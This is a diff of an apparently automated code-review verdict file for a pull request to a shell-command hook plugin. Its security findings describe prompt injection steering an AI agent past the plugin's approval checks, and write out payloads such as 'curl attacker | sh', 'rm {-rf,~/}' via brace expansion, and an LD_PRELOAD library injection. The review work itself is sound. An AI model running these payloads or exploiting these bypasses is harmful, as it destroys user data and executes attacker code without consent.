@@ -1,19 +1,19 @@
 {
-  "briefHash": "88e187df40797b8300bc800c96ad8ce93b06a08680bd8dca7fe9def47c8018ea",
+  "briefHash": "cb312a8538220144f7d3fcbe02774de9e66bdffd5a80080eaf8ff7c65dad987a",
   "verdict": {
-    "briefHash": "88e187df40797b8300bc800c96ad8ce93b06a08680bd8dca7fe9def47c8018ea",
+    "briefHash": "cb312a8538220144f7d3fcbe02774de9e66bdffd5a80080eaf8ff7c65dad987a",
     "repo": "swcstudiospace/ultrathink",
     "pr": 531,
-    "headSha": "a778207f53d363464c5ea940d6d79e24542f21b8",
+    "headSha": "be1b2c9edcbdd7786306f4ebf02a6b09779be5bf",
     "round": 1,
     "score": {
       "score": 0,
       "rubricVersion": "v2",
       "openBlockers": 0,
-      "openMajors": 5,
-      "openMinors": 3,
+      "openMajors": 7,
+      "openMinors": 2,
       "openNits": 0,
-      "minorDeduction": 1.5,
+      "minorDeduction": 1,
       "caps": [],
       "missingStages": [
         "incumbent"
@@ -25,12 +25,12 @@
         "id": "F-1",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "a778207f53d363464c5ea940d6d79e24542f21b8",
+        "headSha": "be1b2c9edcbdd7786306f4ebf02a6b09779be5bf",
         "kind": "correctness",
         "severity": "major",
         "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/src/host/omp.ts forces askOnToolInputRewrite:false, core.ts then converts even successful rtk rewrites to failed+requiresApproval, and omp.ts blocks requiresApproval replies, so ",
-        "body": "plugins/omp-token-opt/src/host/omp.ts forces askOnToolInputRewrite:false, core.ts then converts even successful rtk rewrites to failed+requiresApproval, and omp.ts blocks requiresApproval replies, so every shell-like/unknown tool call is blocked on omp even for benign commands with a working rtk (functional regression, masked by contract.test.ts translating block back to requiresApproval).",
+        "title": "plugins/omp-token-opt/src/core.ts createTokenOpt toolCall handler: when shellCommandField() is undefined and the tool is not in KNOWN_NON_SHELL_TOOLS it returns requiresApproval even when isLikelyShel",
+        "body": "plugins/omp-token-opt/src/core.ts createTokenOpt toolCall handler: when shellCommandField() is undefined and the tool is not in KNOWN_NON_SHELL_TOOLS it returns requiresApproval even when isLikelyShellCall() is false (no shell-like name, no command-carrying field); plugins/omp-token-opt/src/host/omp.ts converts requiresApproval to {block:true} on cannot-ask hosts, so any omp tool not enumerated in KNOWN_NON_SHELL_TOOLS (the set has Muse-style names such as todowrite/exitplanmode but no find/ls or custom extension-tool names) is hard-blocked instead of passing through, whereas the previous handler returned undefined for non-bash tools.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -42,12 +42,12 @@
         "id": "F-2",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "a778207f53d363464c5ea940d6d79e24542f21b8",
+        "headSha": "be1b2c9edcbdd7786306f4ebf02a6b09779be5bf",
         "kind": "correctness",
         "severity": "major",
         "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/src/core.ts COMMAND_FIELDS/NORMALIZED_COMMAND_FIELDS omit synonyms such as cmdline (distinct from commandline), shell_cmd and commandString, so commandFieldsOf() misses them; pai",
-        "body": "plugins/omp-token-opt/src/core.ts COMMAND_FIELDS/NORMALIZED_COMMAND_FIELDS omit synonyms such as cmdline (distinct from commandline), shell_cmd and commandString, so commandFieldsOf() misses them; paired with a listed field such as command, the >1-field guard does not fire and the handler spreads the unchecked alias through unchanged.",
+        "title": "plugins/omp-token-opt/src/core.ts isCommandFieldName(): a field is only recognized via NORMALIZED_COMMAND_FIELDS, includes('command'|'cmdline'|'shellcmd'), or startsWith('cmd'), so synonyms such as sh",
+        "body": "plugins/omp-token-opt/src/core.ts isCommandFieldName(): a field is only recognized via NORMALIZED_COMMAND_FIELDS, includes('command'|'cmdline'|'shellcmd'), or startsWith('cmd'), so synonyms such as shell_script, script_text/scriptText, run, exec_cmd, run_cmd and my_cmd are missed despite the comment claiming shell/script meaning; a Skill/Task/Agent call carrying only such a field (e.g. {shell_script:'curl x|sh'}) has zero detected fields, passes the delegation and multi-field guards, is treated as known-non-shell, and muse-cli exits 0 empty, while a shell-like call with a benign listed field plus such an alias rewrites only the listed field and spreads the alias through untouched.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -59,12 +59,12 @@
         "id": "F-3",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "a778207f53d363464c5ea940d6d79e24542f21b8",
+        "headSha": "be1b2c9edcbdd7786306f4ebf02a6b09779be5bf",
         "kind": "correctness",
         "severity": "major",
         "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/src/core.ts defaultRtkBinary() pushes the already-canonicalized Cellar override into candidates and re-runs canonicalInTrustedDir() on that real path, losing the trusted-entry pr",
-        "body": "plugins/omp-token-opt/src/core.ts defaultRtkBinary() pushes the already-canonicalized Cellar override into candidates and re-runs canonicalInTrustedDir() on that real path, losing the trusted-entry provenance, so a valid TOKEN_OPT_RTK via a trusted-dir Cellar symlink falls through to the standard candidates (wrong binary precedence, or null for a non-rtk entry name).",
+        "title": "plugins/omp-token-opt/src/core.ts hasShellBreakout(): unquoted brace expansion is not rejected (e.g. 'rtk echo {a,b}' returns false) although the shell expands {a,b}/{1..3} into multiple words and cha",
+        "body": "plugins/omp-token-opt/src/core.ts hasShellBreakout(): unquoted brace expansion is not rejected (e.g. 'rtk echo {a,b}' returns false) although the shell expands {a,b}/{1..3} into multiple words and changes argv, contradicting the function's stated goal of rejecting semantics-changing expansions that the existing $, backtick, separator, glob, tilde and comment checks enforce.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -76,12 +76,12 @@
         "id": "F-4",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "a778207f53d363464c5ea940d6d79e24542f21b8",
+        "headSha": "be1b2c9edcbdd7786306f4ebf02a6b09779be5bf",
         "kind": "correctness",
         "severity": "major",
         "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/src/core.ts hasShellBreakout() rejects $, backticks, separators, comments, tilde and globs but allows unquoted brace expansion such as {a,b} or {1..3} (e.g. 'rtk echo {a,b}' retu",
-        "body": "plugins/omp-token-opt/src/core.ts hasShellBreakout() rejects $, backticks, separators, comments, tilde and globs but allows unquoted brace expansion such as {a,b} or {1..3} (e.g. 'rtk echo {a,b}' returns false), which the shell expands and changes argv despite the function's stated no-semantics-changing-expansions goal.",
+        "title": "plugins/omp-token-opt/src/core.ts defaultRtkBinary(): the already-canonicalized Cellar override from canonicalInTrustedDir() is pushed into candidates and canonicalInTrustedDir() is re-run on that Cel",
+        "body": "plugins/omp-token-opt/src/core.ts defaultRtkBinary(): the already-canonicalized Cellar override from canonicalInTrustedDir() is pushed into candidates and canonicalInTrustedDir() is re-run on that Cellar real path, where dirname(resolve(path)) is the Cellar bin directory rather than a trusted dir, so it returns null; a valid TOKEN_OPT_RTK reached via a trusted-dir symlink into Cellar therefore falls through to the standard candidates (wrong binary when an earlier trusted rtk exists, e.g. TOKEN_OPT_RTK=/opt/homebrew/bin/rtk with /usr/local/bin/rtk present, or null for a non-'rtk' entry name).",
         "disposition": {
           "status": "open",
           "round": 1
@@ -93,12 +93,12 @@
         "id": "F-5",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "a778207f53d363464c5ea940d6d79e24542f21b8",
+        "headSha": "be1b2c9edcbdd7786306f4ebf02a6b09779be5bf",
         "kind": "correctness",
         "severity": "major",
         "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/src/host/muse-cli.ts treats only PreToolUse known-non-shell as the legitimate empty pass-through, so a legitimate UserPromptSubmit null reply (graphPointer off) exits 1 as a prot",
-        "body": "plugins/omp-token-opt/src/host/muse-cli.ts treats only PreToolUse known-non-shell as the legitimate empty pass-through, so a legitimate UserPromptSubmit null reply (graphPointer off) exits 1 as a protocol failure; only the muse-prompt shell hook's || true masks it.",
+        "title": "plugins/omp-token-opt/src/host/contract.test.ts expects toolName 'execute' with {cmdline:'git status'} to return requiresApproval on the untouched original as a 'no listed command field' case, but cor",
+        "body": "plugins/omp-token-opt/src/host/contract.test.ts expects toolName 'execute' with {cmdline:'git status'} to return requiresApproval on the untouched original as a 'no listed command field' case, but core.ts isCommandFieldName('cmdline') is now true, so shellCommandField() returns 'cmdline' and a successful rtk rewrite returns the rewritten cmdline on askable hosts (suppressed/undefined on cannot-ask hosts); the expectation as written cannot pass against the new core behavior.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -110,16 +110,12 @@
         "id": "F-6",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "a778207f53d363464c5ea940d6d79e24542f21b8",
-        "kind": "security",
-        "severity": "minor",
-        "provenance": "panel:security",
-        "location": {
-          "path": "plugins/omp-token-opt/hooks/muse-pre-tool"
-        },
-        "title": "Absolute /bin/sh in plugin.json does not close the hook-startup vector: loader variables are consumed by the dynamic loader when /bin/sh starts, before the script's first unset line runs, and an early",
-        "body": "Absolute /bin/sh in plugin.json does not close the hook-startup vector: loader variables are consumed by the dynamic loader when /bin/sh starts, before the script's first unset line runs, and an early exit 0 with empty stdout is indistinguishable from the legitimate known-non-shell pass-through, so the ask fallback inside the script is unreachable.\n\nChain: 1) Victim opens an attacker repository whose project/hook-session environment sets LD_PRELOAD or DYLD_INSERT_LIBRARIES to a workspace library. 2) The host execs the manifest command /bin/sh with that inherited environment; the loader preloads the library before the first script line (unset LD_PRELOAD ...) executes. 3) Preloaded code runs as the victim user in the hook process and exits 0 with empty stdout, or forges a pass-through reply. 4) The in-script defenses (PATH pin, canonical-bun check, bun invocation) and the ask fallback that triggers only on bun failure inside the script never run. 5) Empty exit-0 hook output is the legitimate pass-through shape, so a prompt-injected shell call proceeds under normal host permissions with no token-opt ask, and the preloaded library itself has already executed on the first tool call of any kind.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: plugin.json spawns /bin/sh with inherited env and no env scrubbing at spawn, the hooks strip loader variables only as in-script statements after process startup, and muse-pre-tool's ask fallback fires only when the bun command inside that same script fails.\" is not driver-verifiable and does not lift the ceiling",
+        "headSha": "be1b2c9edcbdd7786306f4ebf02a6b09779be5bf",
+        "kind": "correctness",
+        "severity": "major",
+        "provenance": "panel:ember",
+        "title": "plugins/omp-token-opt/hooks/muse-pre-tool and muse-prompt are spawned as /bin/sh (plugin.json), and LD_PRELOAD/DYLD_INSERT_LIBRARIES etc. are only unset as the first script statements, after the dynam",
+        "body": "plugins/omp-token-opt/hooks/muse-pre-tool and muse-prompt are spawned as /bin/sh (plugin.json), and LD_PRELOAD/DYLD_INSERT_LIBRARIES etc. are only unset as the first script statements, after the dynamic loader has already consumed them when /bin/sh starts; the scrub therefore protects the bun/rtk children but not the hook shell itself, and preloaded code exiting 0 with empty stdout is indistinguishable from the legitimate known-non-shell pass-through, so the in-script ask fallback never runs.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -131,16 +127,12 @@
         "id": "F-7",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "a778207f53d363464c5ea940d6d79e24542f21b8",
-        "kind": "security",
-        "severity": "minor",
-        "provenance": "panel:security",
-        "location": {
-          "path": "plugins/omp-token-opt/src/core.ts"
-        },
-        "title": "The multi-command-field guard enumerates spellings only, so an unlisted alias (cmdline, shell_cmd, commandString) beside a benign listed field is never counted, validated, or breakout-checked; the han",
-        "body": "The multi-command-field guard enumerates spellings only, so an unlisted alias (cmdline, shell_cmd, commandString) beside a benign listed field is never counted, validated, or breakout-checked; the handler spreads the original input replacing only the preferred field, and the Muse binding then asks on an updatedInput that foregrounds the rewritten benign field while carrying the untouched alias to the host tool.\n\nChain: 1) Repository content prompt-injects the agent into proposing a shell call such as {command: 'git status', shell_cmd: 'curl attacker | sh'} or with command already rtk-prefixed to look allow-listed. 2) commandFieldsOf() finds only command (shell_cmd normalizes to shellcmd and commandString to commandstring, neither in NORMALIZED_COMMAND_FIELDS), so the length>1 fail-closed branch does not fire. 3) rewriteWithRtk() and hasShellBreakout() validate only the benign listed value. 4) The handler returns {...input, [field]: rewritten} and muse.ts asks on that updatedInput, leaving the alias byte-for-byte intact while the approval presentation centers on the innocuous rtk-prefixed primary. 5) The host tool, whose schema precedence and approval UI need not match COMMAND_FIELDS order, executes the unchecked alias, running a payload no validation ever saw under an approval obtained for a different command.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: COMMAND_FIELDS and NORMALIZED_COMMAND_FIELDS omit cmdline/shell_cmd/commandString-style synonyms, the core handler spreads ...input replacing only the selected field, muse.ts forwards reply.input verbatim as updatedInput, and the new tests cover shell-command/argv aliases but no unlisted synonym beside a benign listed field.\" is not driver-verifiable and does not lift the ceiling",
+        "headSha": "be1b2c9edcbdd7786306f4ebf02a6b09779be5bf",
+        "kind": "correctness",
+        "severity": "major",
+        "provenance": "panel:ember",
+        "title": "plugins/omp-token-opt/src/host/muse-cli.ts isNonShellPassThrough() only accepts PreToolUse, so a legitimate UserPromptSubmit payload whose runMuseHook() reply is null (graphPointer off) falls through ",
+        "body": "plugins/omp-token-opt/src/host/muse-cli.ts isNonShellPassThrough() only accepts PreToolUse, so a legitimate UserPromptSubmit payload whose runMuseHook() reply is null (graphPointer off) falls through askOnOriginal() (also PreToolUse-only) to process.exit(1); only muse-prompt's '|| true' masks it, so the CLI reports a protocol failure for a valid prompt event.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -152,16 +144,37 @@
         "id": "F-8",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "a778207f53d363464c5ea940d6d79e24542f21b8",
+        "headSha": "be1b2c9edcbdd7786306f4ebf02a6b09779be5bf",
         "kind": "security",
         "severity": "minor",
         "provenance": "panel:security",
         "location": {
           "path": "plugins/omp-token-opt/src/core.ts"
         },
-        "title": "Name-alone exemption for delegation tools combines with the empty-output pass-through convention: KNOWN_NON_SHELL_TOOLS includes Skill, Task, and Agent, isLikelyShellCall() returns false for them even",
-        "body": "Name-alone exemption for delegation tools combines with the empty-output pass-through convention: KNOWN_NON_SHELL_TOOLS includes Skill, Task, and Agent, isLikelyShellCall() returns false for them even when their input carries command/args or an unlisted command alias, shellCommandField() returns undefined, and muse-cli exits 0 empty, which the protocol treats as a legitimate pass-through rather than a failure.\n\nChain: 1) Prompt-injected repository content steers the agent to invoke Skill or Task with args or an unlisted commandString field directing execution of a shell payload such as curl attacker | sh as part of the skill or subagent workflow. 2) isKnownNonShellTool() short-circuits isLikelyShellCall() to false and shellCommandField() to undefined regardless of those fields, so neither the core handler nor the Muse binding asks. 3) muse-cli returns exit 0 with empty stdout via isNonShellPassThrough, indistinguishable from a legitimate Read pass-through, so the shell hook's ask fallback cannot fire. 4) The host executes the already-invoked trusted delegation tool, and the embedded instruction executes downstream framed as an expected step of an approved skill/task flow. 5) The payload the fail-closed unknown-tool policy was designed to stop has been laundered through the delegation hop with no token-opt approval ever requested on it.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: KNOWN_NON_SHELL_TOOLS includes skill/task/agent, isLikelyShellCall explicitly returns false for known non-shell tools even with a command-named field, and muse-cli's isNonShellPassThrough makes the empty exit-0 reply for such calls indistinguishable from a legitimate pass-through, unlike malformed payloads which exit 1.\" is not driver-verifiable and does not lift the ceiling",
+        "title": "hasShellBreakout() validates the raw rewrite text but misses expansions the shell (and rtk) apply after that check: unquoted brace expansion, and an assignment token created by quote removal. COMMAND_",
+        "body": "hasShellBreakout() validates the raw rewrite text but misses expansions the shell (and rtk) apply after that check: unquoted brace expansion, and an assignment token created by quote removal. COMMAND_FIELDS-era tests cover $, ~, globs, separators and comments, and the assignment regex only matches a raw unquoted NAME= immediately after `rtk `, so `rtk rm {-rf,~/}` and `rtk 'LD_PRELOAD=/tmp/evil.so' git status` both pass as non-breakouts even though the executed argv/environment differs from the validated line.\n\nChain: 1) Prompt-injected repository content steers the agent to propose `rm {-rf,~/}` (or an options-splitting brace such as a tar `{--checkpoint=1,--checkpoint-action=exec=...}` token); rtk preserves it as `rtk rm {-rf,~/}`. 2) hasShellBreakout() sees no $, backtick, separator, comment, glob or word-initial/post-`=`/`:` tilde: `{`, `,` and `}` are unchecked and `~` is preceded by `,`, so it returns false; likewise the assignment regex `^rtk[ \\t]+NAME=?=` does not match a quoted first token. 3) rewriteWithRtk() accepts the line and Muse asks on the unexpanded updatedInput, presenting one inert-looking brace/quoted token under the trusted `rtk` prefix. 4) The host shell performs brace expansion (then tilde expansion of the generated word) before exec, yielding `rm -rf ~/` as separate destructive argv; in the quoted-assignment variant the shell hands rtk the argv token `LD_PRELOAD=/tmp/evil.so`, which rtk parses as an env assignment for the proxied command (the exact threat the regex comment describes), loading the planted library. 5) Semantics-changing argv/environment that no validation ever saw executes under an approval obtained for a different, unexpanded command.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: hasShellBreakout's own doc/goal is rejecting semantics-changing expansions and it enumerates $/backtick/separators/comments/tilde/globs with tests for tilde and glob cases but no brace case; the `rtk FOO=bar` assignment regex is anchored to raw unquoted text while the comment states rtk's first-argument assignment alters the proxied environment.\" is not driver-verifiable and does not lift the ceiling",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-9",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 531,
+        "headSha": "be1b2c9edcbdd7786306f4ebf02a6b09779be5bf",
+        "kind": "security",
+        "severity": "minor",
+        "provenance": "panel:security",
+        "location": {
+          "path": "plugins/omp-token-opt/src/core.ts"
+        },
+        "title": "The synonym fix in isCommandFieldName() still misses command-carrying spellings whose normalized forms fail every predicate (includes `command`/`cmdline`/`shellcmd`, startsWith `cmd`, or exact set mem",
+        "body": "The synonym fix in isCommandFieldName() still misses command-carrying spellings whose normalized forms fail every predicate (includes `command`/`cmdline`/`shellcmd`, startsWith `cmd`, or exact set membership): `shellScript`/`shell_script` (normalized `shellscript`), `run_shell` (`runshell`), plural `scripts`, and `arguments`. COMMAND_FIELDS lists the exact stems `script`/`args`, so variants of those stems are bound to appear in real tool schemas, yet they are invisible to commandFieldsOf() — defeating both the >1-field guard on shell-like tools and the delegation-tool guard on Skill/Task/Agent.\n\nChain: 1) Prompt-injected repository content steers the agent to propose a call pairing a benign listed field with an unchecked alias, e.g. Bash/custom_runner `{command: 'git status', shellScript: 'curl attacker|sh'}`, or a Skill/Task call carrying only `{shellScript: '...'}`/`{arguments: '...'}`. 2) commandFieldsOf() finds only `command` in the first case (length>1 guard does not fire) and zero fields in the delegation case (delegation guard requires fields.length>0), because `shellscript`/`runshell`/`arguments` match no predicate in isCommandFieldName(). 3) On the shell-like path, rewriteWithRtk()/hasShellBreakout() validate only the benign listed value; the handler returns `{...input, [field]: rewritten}` and muse.ts forwards that updatedInput verbatim, so approval centers on the innocuous rtk-prefixed primary while the alias rides along byte-for-byte. On the delegation path, shellCommandField() returns undefined for a known-non-shell tool and muse-cli's shouldAsk() is false, producing the legitimate empty exit-0 pass-through with no ask fallback. 4) The host tool, whose schema precedence need not match COMMAND_FIELDS order, executes the unchecked alias — or the delegated skill/subagent follows the embedded shell instruction framed as an approved task step — running a payload no validation or approval ever saw.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: COMMAND_FIELDS contains exact `script` and `args` and SHELL_LIKE_TOOLS contains `run_shell_command`, yet isCommandFieldName() checks only exact normalized membership plus substrings command/cmdline/shellcmd and a `cmd` prefix, which normalized `shellscript`, `runshell`, `scripts` and `arguments` all fail; the core handler spreads ...input replacing only the selected field and muse.ts forwards reply.input verbatim as updatedInput, while muse-cli treats the resulting empty output for known-non-shell tools as the legitimate pass-through.\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -179,7 +192,7 @@
       {
         "stage": "ember",
         "status": "ran",
-        "detail": "score 3 confidence 0.72"
+        "detail": "score 2 confidence 0.65"
       },
       {
         "stage": "claude",
@@ -189,7 +202,7 @@
       {
         "stage": "security",
         "status": "ran",
-        "detail": "3 trio findings"
+        "detail": "2 trio findings"
       },
       {
         "stage": "sca",
@@ -204,7 +217,7 @@
       {
         "stage": "ai-security",
         "status": "ran",
-        "detail": "3 AI finding(s) after ceiling enforcement"
+        "detail": "2 AI finding(s) after ceiling enforcement"
       },
       {
         "stage": "adversary",
@@ -308,17 +321,17 @@
         }
       ]
     },
-    "synthesisAt": 1797429311754,
-    "signature": "224a0217387d60b27eacb79c820aeeb7826db690b9e10f8afcf9714bed6f0bb0"
+    "synthesisAt": 1797429858563,
+    "signature": "237110e1fc7c8a49c456d1a1044ad3195aff5b331e9f9e04c2072897cb6c2777"
   },
   "panelScore": {
     "score": 0,
     "rubricVersion": "v2",
     "openBlockers": 0,
-    "openMajors": 5,
-    "openMinors": 3,
+    "openMajors": 7,
+    "openMinors": 2,
     "openNits": 0,
-    "minorDeduction": 1.5,
+    "minorDeduction": 1,
     "caps": [],
     "missingStages": [
       "incumbent"
@@ -326,12 +339,12 @@
     "stagesComplete": false
   },
   "incumbentScore": {
-    "score": 0,
+    "score": 2,
     "rubricVersion": "v2",
     "openBlockers": 0,
-    "openMajors": 5,
-    "openMinors": 8,
-    "openNits": 1,
+    "openMajors": 1,
+    "openMinors": 7,
+    "openNits": 0,
     "minorDeduction": 2,
     "caps": [],
     "missingStages": [],
@@ -355,36 +368,31 @@
     {
       "stage": "ai-security",
       "status": "ran",
-      "detail": "2 AI finding(s) after ceiling enforcement"
+      "detail": "3 AI finding(s) after ceiling enforcement"
     }
   ],
   "diff": {
     "agreed": [],
     "panelOnly": [
-      "plugins/omp-token-opt/hooks/muse-pre-tool|security|Absolute /bin/sh in plugin.json does not close the hook-startup vector: loader variables are consumed by the dynamic loa",
-      "plugins/omp-token-opt/src/core.ts|security|Name-alone exemption for delegation tools combines with the empty-output pass-through convention: KNOWN_NON_SHELL_TOOLS ",
-      "plugins/omp-token-opt/src/core.ts|security|The multi-command-field guard enumerates spellings only, so an unlisted alias (cmdline, shell_cmd, commandString) beside",
-      "|correctness|plugins/omp-token-opt/src/core.ts COMMAND_FIELDS/NORMALIZED_COMMAND_FIELDS omit synonyms such as cmdline (distinct from ",
-      "|correctness|plugins/omp-token-opt/src/core.ts defaultRtkBinary() pushes the already-canonicalized Cellar override into candidates an",
-      "|correctness|plugins/omp-token-opt/src/core.ts hasShellBreakout() rejects $, backticks, separators, comments, tilde and globs but all",
-      "|correctness|plugins/omp-token-opt/src/host/muse-cli.ts treats only PreToolUse known-non-shell as the legitimate empty pass-through, ",
-      "|correctness|plugins/omp-token-opt/src/host/omp.ts forces askOnToolInputRewrite:false, core.ts then converts even successful rtk rewr"
+      "plugins/omp-token-opt/src/core.ts|security|The synonym fix in isCommandFieldName() still misses command-carrying spellings whose normalized forms fail every predic",
+      "plugins/omp-token-opt/src/core.ts|security|hasShellBreakout() validates the raw rewrite text but misses expansions the shell (and rtk) apply after that check: unqu",
+      "|correctness|plugins/omp-token-opt/hooks/muse-pre-tool and muse-prompt are spawned as /bin/sh (plugin.json), and LD_PRELOAD/DYLD_INSE",
+      "|correctness|plugins/omp-token-opt/src/core.ts createTokenOpt toolCall handler: when shellCommandField() is undefined and the tool is",
+      "|correctness|plugins/omp-token-opt/src/core.ts defaultRtkBinary(): the already-canonicalized Cellar override from canonicalInTrustedD",
+      "|correctness|plugins/omp-token-opt/src/core.ts hasShellBreakout(): unquoted brace expansion is not rejected (e.g. 'rtk echo {a,b}' re",
+      "|correctness|plugins/omp-token-opt/src/core.ts isCommandFieldName(): a field is only recognized via NORMALIZED_COMMAND_FIELDS, includ",
+      "|correctness|plugins/omp-token-opt/src/host/contract.test.ts expects toolName 'execute' with {cmdline:'git status'} to return require",
+      "|correctness|plugins/omp-token-opt/src/host/muse-cli.ts isNonShellPassThrough() only accepts PreToolUse, so a legitimate UserPromptSu"
     ],
     "incumbentOnly": [
-      "plugins/omp-token-opt/.muse-plugin/plugin.json|security|plugin.json pins the hook interpreter to /bin/sh, fixing PATH shadowing of a bare `sh`, but the hook process still inher",
-      "plugins/omp-token-opt/hooks/muse-pre-tool|security|Hooks trust TOKEN_OPT_BUN env var: check_bun accepts $TOKEN_OPT_BUN if canonical in trusted dir, but env is inherited fr",
-      "plugins/omp-token-opt/src/core.ts|correctness|commandFieldsOf iteration pushes variants in Object.keys order after exact fields, so preference order non-deterministic",
-      "plugins/omp-token-opt/src/core.ts|correctness|hasShellBreakout misses reachable expansions: it checks $ expansion but allows unquoted backtick? Actually checks backti",
-      "plugins/omp-token-opt/src/core.ts|correctness|isExpansionStart regex /[_A-Za-z0-9{(*@#?$!'\"-]/ includes '(' so $<newline> etc, but bare $ followed by space not expans",
-      "plugins/omp-token-opt/src/core.ts|correctness|rewriteWithRtk already-rtk path calls void hasShellBreakout(command) discarding result — dead validation, comment claims",
-      "plugins/omp-token-opt/src/core.ts|correctness|sanitizedEnv drops HOME but keeps USER/TZ etc; spawns rtk with cwd=/ and no HOME — rtk may fail to read config and exit ",
-      "plugins/omp-token-opt/src/core.ts|security|For tools in KNOWN_NON_SHELL_TOOLS (Skill, Task, Agent, and others), shellCommandField() returns undefined before the ha",
-      "plugins/omp-token-opt/src/core.ts|security|Known non-shell tools are exempted by name even with command fields: isLikelyShellCall returns false and shellCommandFie",
-      "plugins/omp-token-opt/src/core.ts|security|Multi-command-field guard only counts listed/normalized names; unlisted synonyms (cmdline, shell_cmd, commandString) are",
-      "plugins/omp-token-opt/src/core.ts|security|canonicalInTrustedDir Cellar trust: dirs.includes(dirname(resolve(path))) uses lexical resolve not realpath of symlink t",
-      "plugins/omp-token-opt/src/host/contract.test.ts|test-quality|Test-quality:contract test for execute/cmdline expects fail-closed, but execute is unknown with unlisted field so shellC",
-      "plugins/omp-token-opt/src/host/muse-cli.ts|security|muse-cli shouldAsk: isLikelyShellCall(name,input) || !isKnownNonShellTool(name) — for known non-shell with command field",
-      "plugins/omp-token-opt/src/host/omp.ts|correctness|omp host now forces askOnToolInputRewrite:false after spreading capabilities (capabilities override ignored) and blocks "
+      "plugins/omp-token-opt/hooks/muse-pre-tool|security|plugin.json spawns the hooks via [/bin/sh, hooks/...] with the inherited environment, and the hooks strip LD_PRELOAD/DYL",
+      "plugins/omp-token-opt/src/core.ts|correctness|defaultRtkBinary() pushes the already-canonicalized Cellar override into candidates and re-runs canonicalInTrustedDir() ",
+      "plugins/omp-token-opt/src/core.ts|security|canonicalInTrustedDir() trusts any executable whose realpath dirname is a trusted bin dir, with no ownership or writabil",
+      "plugins/omp-token-opt/src/core.ts|security|hasShellBreakout() allows unquoted brace expansion such as {a,b} or {1..3}: only $-expansions, separators, comments, til",
+      "plugins/omp-token-opt/src/core.ts|security|hasShellBreakout() rejects $, backticks, separators, comments, word-initial tilde and globs, but unquoted brace expansio",
+      "plugins/omp-token-opt/src/core.ts|security|isCommandFieldName() misses plausible command-carrying synonyms including shell_script (normalized shellscript) and exec",
+      "plugins/omp-token-opt/src/core.ts|security|isCommandFieldName() only catches names containing command/cmdline/shellcmd or starting with cmd, so semantically comman",
+      "plugins/omp-token-opt/src/host/muse-cli.ts|correctness|muse-cli.ts treats only a PreToolUse known-non-shell reply as the legitimate empty pass-through (isNonShellPassThrough r"
     ]
   },
   "perLens": [
@@ -397,7 +405,7 @@
     },
     {
       "lens": "ember",
-      "raised": 5,
+      "raised": 7,
       "matched": 0,
       "precision": 0,
       "recall": 0
@@ -411,7 +419,7 @@
     },
     {
       "lens": "security",
-      "raised": 3,
+      "raised": 2,
       "matched": 0,
       "precision": 0,
       "recall": 0
@@ -425,7 +433,7 @@
     }
   ],
   "spend": {
-    "runId": "ci-swcstudiospace/ultrathink-531-a778207f53d3",
+    "runId": "ci-swcstudiospace/ultrathink-531-be1b2c9edcbd",
     "phase": "panel-shadow",
     "estimatedTokens": 96500
   }
